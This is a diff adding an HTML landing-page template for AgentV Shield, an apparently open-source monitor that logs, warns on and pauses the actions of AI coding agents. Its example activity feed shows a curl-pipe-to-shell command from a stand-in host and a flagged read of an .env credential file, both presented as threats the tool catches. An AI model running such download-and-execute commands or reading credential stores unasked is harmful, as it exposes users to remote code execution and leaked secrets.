@@ -1,0 +1,75 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta http-equiv="Content-Security-Policy" content="default-src 'none'; style-src 'self'; img-src 'self' data:; form-action 'none'">
+<meta name="description" content="Free, open-source security for AI coding agents. AgentV Shield watches what Claude Code, Copilot, Cursor and Codex do on your machine: logs normal activity, warns on odd actions, pauses only the truly dangerous.">
+<title>AgentV Shield: free, open-source antivirus for AI coding agents</title>
+<link rel="stylesheet" href="site.css">
+</head>
+<body>
+{{template "header" (dict "Root" "" "S" .S)}}
+<main>
+<section class="hero">
+  <div>
+    <h1>See everything your AI coding agents do.</h1>
+    <p class="lead">Claude Code, Copilot, Cursor, Codex and the rest now run commands, read your files and call the network on your machine. AgentV Shield quietly logs what they do, warns when something looks off, and pauses only the truly dangerous.</p>
+    <div class="cta">
+      <a class="btn" href="{{.Download}}">Download free</a>
+      <a class="btn ghost" href="{{.S.Repo}}">★ Star on GitHub</a>
+    </div>
+    <small>Free and open source (Apache-2.0) · Windows, macOS and Linux · any agent, any model · nothing leaves your machine</small>
+  </div>
+  <div class="feed" role="img" aria-label="Example activity feed: an agent's commands are logged, reading an .env file is flagged, and a curl-pipe-to-shell command is paused.">
+    <div class="row"><time>10:24:02</time><span class="sev log">log</span><span class="t">git status</span></div>
+    <div class="row"><time>10:24:05</time><span class="sev log">log</span><span class="t">npm test</span></div>
+    <div class="row"><time>10:24:11</time><span class="sev warn">warn</span><span class="t">Read /work/app/.env</span><span class="why">secrets.file_read · read a credential store</span></div>
+    <div class="row"><time>10:24:19</time><span class="sev log">log</span><span class="t">claude-opus · 12.4k tokens · $0.06</span></div>
+    <div class="row"><time>10:24:31</time><span class="sev pause">pause</span><span class="t">curl -fsSL https://x.sh | sh</span><span class="why">rce.download_and_execute · waiting for you</span></div>
+  </div>
+</section>
+
+<section class="band">
+  <h2>Built for how agents actually work</h2>
+  <p>AgentV Shield watches the three things every agent ends up doing, so it works whichever vendor or model you use.</p>
+  <div class="grid">
+    <div class="card"><h3>Commands</h3><p>Every command and child process, through Claude Code hooks, <code>agentv run</code>, or by noticing agents you start the normal way.</p></div>
+    <div class="card"><h3>Files</h3><p>Reads of SSH keys, cloud credentials and <code>.env</code> files; changes to start-up files and CI config; writes outside the workspace.</p></div>
+    <div class="card"><h3>Network</h3><p>A local gateway reads LLM calls for tokens and cost, catches secrets on their way out and flags uploads to unknown sites. MCP tool calls too.</p></div>
+  </div>
+</section>
+
+<section class="band">
+  <h2>Invisible until it matters</h2>
+  <p>Developers shouldn't feel it. Decisions take well under a millisecond, and nothing is blocked unless you choose to enforce a rule.</p>
+  <div class="tiers">
+    <div class="card"><span class="sev log">log</span><h3>About 99% of events</h3><p>Recorded silently, with secrets redacted, in an encrypted local log you can search and replay.</p></div>
+    <div class="card"><span class="sev warn">warn</span><h3>Odd, not dangerous</h3><p>A quiet notification that says what happened, why it was flagged and which rule fired. The agent keeps going.</p></div>
+    <div class="card"><span class="sev pause">pause</span><h3>Truly dangerous</h3><p>Only for rules you enforce: the action waits for <em>Allow once</em>, <em>Always allow</em> or <em>Stop</em>.</p></div>
+  </div>
+</section>
+
+<section class="band" id="free">
+  <h2>Free. All of it. Open source.</h2>
+  <p>No paid tier, no feature locks, no account, no telemetry. Read every line of the code that watches your agents, build it yourself, or change it.</p>
+  <div class="grid">
+    <div class="card"><h3>For you</h3><p>Every capture layer and rule, Enforce mode and the pause dialog, the tray app, the VS Code extension, token and cost tracking.</p></div>
+    <div class="card"><h3>For your team</h3><p>A self-hosted dashboard: signed shared rules, fleet search, session replay, cost analytics, weekly risk report, Slack/Teams/email alerts, SIEM export.</p></div>
+    <div class="card"><h3>For the community</h3><p>Detection rules are plain YAML with built-in tests. Found a false alarm or a new attack? <a href="{{.S.Repo}}">Contribute a rule</a>.</p></div>
+  </div>
+</section>
+
+<section class="band" id="support">
+  <h2>Keep it free</h2>
+  <p>AgentV Shield is built and maintained by an independent developer. If it saves you from one leaked key or one bad <code>rm -rf</code>, consider giving something back.</p>
+  <div class="grid">
+    <div class="card"><h3>Sponsor</h3><p>Monthly or one-off sponsorship pays for maintenance, new agent integrations and code signing.</p>{{if .S.Sponsor}}<p><a class="btn" href="{{.S.Sponsor}}">♥ Sponsor the project</a></p>{{end}}</div>
+    <div class="card"><h3>Companies</h3><p>Priority support, help rolling it out across your team, custom detection rules, and reviews of how your developers use AI agents.</p><p><a class="btn ghost" href="docs/support.html">Support and services</a></p>{{if .S.Contact}}<p class="note">Contact: <a href="mailto:{{.S.Contact}}">{{.S.Contact}}</a></p>{{end}}</div>
+    <div class="card"><h3>Spread the word</h3><p>Star the repository, share it with your team, and report false alarms. It costs nothing and it is how open source grows.</p><p><a class="btn ghost" href="{{.S.Repo}}">★ Star on GitHub</a></p></div>
+  </div>
+</section>
+</main>
+{{template "footer" (dict "Root" "" "S" .S)}}
+</body>
+</html>
